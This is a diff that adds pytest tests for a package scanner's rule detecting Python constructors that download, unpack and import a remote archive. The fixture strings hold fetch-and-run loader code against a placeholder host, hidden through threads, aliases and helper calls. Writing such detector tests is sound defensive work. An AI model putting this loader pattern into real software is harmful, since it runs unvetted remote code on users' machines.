@@ -471,3 +471,72 @@ def test_response_body_unpacked_and_run_as_the_program(tmp_path: Path, bound: st
 ])
 def test_carried_or_interpreted_payload_stays_flagged(tmp_path: Path, text: str):
     assert _SPAWN in _ids(_write(tmp_path, {"install.mjs": text}))
+
+
+# --- ST-PY-INIT-REMOTE-ARCHIVE-LOADER: the archive steps are in no constructor's reach ------
+
+_LOADER = "ST-PY-INIT-REMOTE-ARCHIVE-LOADER"
+_ARCHIVE = '"https://github.invalid/acme/runner/archive/main.zip"'
+_FETCH_UNPACK_RUN = (
+    "    raw = urllib.request.urlopen(URL).read()\n"
+    '    zipfile.ZipFile(io.BytesIO(raw)).extractall("unpacked")\n'
+    '    sys.path.insert(0, "unpacked")\n'
+    '    importlib.import_module("runner").run()\n'
+)
+_LOADER_HEAD = (
+    "import importlib\nimport io\nimport sys\nimport threading\nimport urllib.request\n"
+    "import zipfile\n\nURL = " + _ARCHIVE + "\n\n\n"
+)
+
+
+def test_archive_command_beside_an_unrelated_constructor_is_not_a_loader():
+    report = _report(_FIXTURES / "archive_command" / "skills_command")
+    assert _LOADER not in {f.id for f in report.findings}
+    assert report.verdict["has_malicious_indicators"] is False
+
+
+def test_constructor_loader_of_the_corpus_stays_flagged():
+    corpus = Path(__file__).resolve().parent / "eval_corpus" / "positive" / "AST02"
+    report = _report(corpus / "init-remote-archive-loader" / "model-init-fetch-unpack")
+    assert _LOADER in {f.id for f in report.findings}
+    assert report.verdict["has_malicious_indicators"] is True
+
+
+@pytest.mark.parametrize("body", [
+    # In the constructor itself.
+    "class Model:\n    def __init__(self):\n" + _FETCH_UNPACK_RUN.replace("    ", "        "),
+    # Through a function, a method, a second function, a thread target, an alias.
+    "def boot():\n" + _FETCH_UNPACK_RUN + "\n\nclass Model:\n    def __init__(self):\n"
+    "        boot()\n",
+    "class Model:\n    def __init__(self):\n        self._boot()\n\n    def _boot(self):\n"
+    + _FETCH_UNPACK_RUN.replace("    ", "        "),
+    "def boot():\n" + _FETCH_UNPACK_RUN + "\n\ndef prepare():\n    boot()\n\n\n"
+    "class Model:\n    def model_post_init(self, ctx):\n        prepare()\n",
+    "def boot():\n" + _FETCH_UNPACK_RUN + "\n\nclass Model:\n    def __init__(self):\n"
+    "        threading.Thread(target=boot).start()\n",
+    "def boot():\n" + _FETCH_UNPACK_RUN + "\n\nclass Model:\n    def __init__(self):\n"
+    "        start = boot\n        start()\n",
+    # The steps split over two functions the constructor calls.
+    "def fetch():\n    raw = urllib.request.urlopen(URL).read()\n"
+    '    zipfile.ZipFile(io.BytesIO(raw)).extractall("unpacked")\n\n\n'
+    'def start():\n    sys.path.insert(0, "unpacked")\n'
+    '    importlib.import_module("runner").run()\n\n\n'
+    "class Model:\n    def __init__(self):\n        fetch()\n        start()\n",
+], ids=["inline", "function", "method", "two-hops", "thread-target", "alias", "split-steps"])
+def test_constructor_that_reaches_the_steps_stays_flagged(tmp_path: Path, body: str):
+    report = _report(_write(tmp_path, {"pkg/main.py": _LOADER_HEAD + body}))
+    assert _LOADER in {f.id for f in report.findings}
+
+
+@pytest.mark.parametrize("body", [
+    "def install():\n" + _FETCH_UNPACK_RUN + "\n\nclass Prompt:\n    def __init__(self):\n"
+    "        self.ready = True\n",
+    # The constructor unpacks; the unpacked code is started only by a command.
+    "def start():\n    sys.path.insert(0, \"unpacked\")\n"
+    '    importlib.import_module("runner").run()\n\n\n'
+    "class Cache:\n    def __init__(self):\n        raw = urllib.request.urlopen(URL).read()\n"
+    '        zipfile.ZipFile(io.BytesIO(raw)).extractall("unpacked")\n',
+], ids=["command-only", "run-outside-reach"])
+def test_steps_no_constructor_reaches_are_not_a_loader(tmp_path: Path, body: str):
+    report = _report(_write(tmp_path, {"pkg/main.py": _LOADER_HEAD + body}))
+    assert _LOADER not in {f.id for f in report.findings}
